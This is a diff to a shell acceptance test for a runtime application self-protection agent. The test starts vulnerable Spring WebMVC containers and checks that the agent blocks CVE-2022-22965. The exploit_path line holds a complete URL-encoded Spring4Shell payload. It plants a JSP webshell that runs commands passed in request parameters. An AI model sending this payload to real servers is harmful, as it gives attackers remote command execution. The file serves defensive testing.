@@ -12,13 +12,13 @@ protected_port="${OHMYRASP_VULHUB_SPRING_WEBMVC_PROTECTED_PORT:-18291}"
 source acceptance/lib/agent-build.sh
 # shellcheck source=acceptance/lib/events.sh
 source acceptance/lib/events.sh
-host_agent_jar="$(ohmyrasp_agent_jar "$(pwd)/agents/java11/build/libs/ohmyrasp-agent-java11.jar")"
+host_agent_jar="$(ohmyrasp_agent_jar "$(pwd)/agents/all/build/libs/ohmyrasp-agent-all.jar")"
 baseline_dir="logs/vulhub-spring-webmvc-5.3.17-java11-baseline"
 protected_dir="logs/vulhub-spring-webmvc-5.3.17-java11-protected"
 protected_log="${protected_dir}/events.jsonl"
 exploit_path='/?class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di%20if(%22j%22.equals(request.getParameter(%22pwd%22)))%7B%20java.io.InputStream%20in%20%3D%20%25%7Bc1%7Di.getRuntime().exec(request.getParameter(%22cmd%22)).getInputStream()%3B%20int%20a%20%3D%20-1%3B%20byte%5B%5D%20b%20%3D%20new%20byte%5B2048%5D%3B%20while((a%3Din.read(b))%21%3D-1)%7B%20out.println(new%20String(b))%3B%20%7D%20%7D%20%25%7Bsuffix%7Di&class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp&class.module.classLoader.resources.context.parent.pipeline.first.directory=webapps/ROOT&class.module.classLoader.resources.context.parent.pipeline.first.prefix=tomcatwar&class.module.classLoader.resources.context.parent.pipeline.first.fileDateFormat='
 
-ohmyrasp_build :agents:java11:agentJava11Jar
+ohmyrasp_build :agents:all:agentAllJar
 
 rm -rf "$baseline_dir" "$protected_dir"
 mkdir -p "$baseline_dir" "$protected_dir"
@@ -39,9 +39,9 @@ docker run -d --name "$baseline_name" -p "${baseline_port}:8080" \
   "$image" >/dev/null
 
 docker run -d --name "$protected_name" -p "${protected_port}:8080" \
-  -v "${host_agent_jar}:/opt/ohmyrasp/ohmyrasp-agent-java11.jar:ro" \
+  -v "${host_agent_jar}:/opt/ohmyrasp/ohmyrasp-agent-all.jar:ro" \
   -v "$(pwd)/${protected_dir}:/opt/ohmyrasp/logs" \
-  -e CATALINA_OPTS="-javaagent:/opt/ohmyrasp/ohmyrasp-agent-java11.jar -Dohmyrasp.java11.log=/opt/ohmyrasp/logs/events.jsonl -Dohmyrasp.java11.block=true" \
+  -e CATALINA_OPTS="-javaagent:/opt/ohmyrasp/ohmyrasp-agent-all.jar -Dohmyrasp.log=/opt/ohmyrasp/logs/events.jsonl -Dohmyrasp.block=true" \
   "$image" >/dev/null
 
 wait_for() {
@@ -83,12 +83,12 @@ send_log_write_request() {
 wait_for "$baseline_name" "$baseline_port"
 wait_for "$protected_name" "$protected_port"
 
-if ! grep -q '"event":"ohmyrasp-java11-agent-start"' "$protected_log"; then
+if ! ohmyrasp_agent_started "$protected_log"; then
   cat "$protected_log" >&2 || true
-  echo "missing Java 11 startup event in Spring WebMVC protected container" >&2
+  echo "missing agent start event in Spring WebMVC protected container" >&2
   exit 1
 fi
-if grep -q '"event":"ohmyrasp-detection"' "$protected_log"; then
+if grep -q '"kind":"detection"' "$protected_log"; then
   cat "$protected_log" >&2
   echo "Spring WebMVC protected startup produced a detection before the exploit request" >&2
   exit 1
@@ -135,11 +135,10 @@ if [[ "$baseline_shell_status" != "200" ]] || ! grep -q 'uid=' "${baseline_dir}/
 fi
 
 if docker exec "$protected_name" sh -c 'test -e /usr/local/tomcat/webapps/ROOT/tomcatwar.jsp'; then
-  echo "protected Spring WebMVC wrote tomcatwar.jsp despite Java11 RASP; statuses ${protected_config_status}, ${protected_write_status}" >&2
+  echo "protected Spring WebMVC wrote tomcatwar.jsp despite the agent; statuses ${protected_config_status}, ${protected_write_status}" >&2
   exit 1
 fi
-ohmyrasp_expect_block "$protected_log" "Spring WebMVC CVE-2022-22965" \
-  java11_request_java_bean_pollution java11_file_script_write
+ohmyrasp_expect_block "$protected_log" "Spring WebMVC CVE-2022-22965" request_java_bean_pollution writeFile_script
 wait_for "$protected_name" "$protected_port"  # and the application still serves
 
 echo "vulhub Spring WebMVC 5.3.17 CVE-2022-22965 Java11 acceptance passed"
